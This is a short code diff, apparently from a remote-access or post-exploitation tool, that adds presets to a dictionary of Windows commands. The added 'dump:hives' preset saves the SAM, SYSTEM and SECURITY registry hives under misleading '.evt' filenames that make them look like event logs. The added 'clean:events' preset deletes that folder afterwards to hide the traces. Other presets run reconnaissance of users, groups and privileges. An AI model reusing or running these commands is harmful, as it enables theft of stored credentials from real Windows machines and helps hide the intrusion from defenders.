@@ -55,6 +55,7 @@ PRESETS = {
     'ip': 'ipconfig',
     'users': 'net user',
     'admins': 'net localgroup administrators',
+    'groups':'net localgroup',
     'shares': 'net share',
     'arp': 'arp -a',
     'av': 'sc query Windefend',
@@ -62,6 +63,12 @@ PRESETS = {
     'priv': 'whoami /priv',
     'ls':'dir',
     'dir:users':'dir c:\\users',
+
+    'list:group':'net localgroup',
+    
+    'dump:hives':'(if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events") & mkdir "C:\\ProgramData\\Events" & reg save hklm\\sam C:\\ProgramData\\Events\\Jobs.evt /y & reg save hklm\\system C:\\ProgramData\\Events\\Logs.evt /y & reg save hklm\\security C:\\ProgramData\\Events\\Errors.evt /y',
+    
+    'clean:events':'if exist "C:\\ProgramData\\Events" rmdir /s /q "C:\\ProgramData\\Events"',
 }
 
 def load_modules():
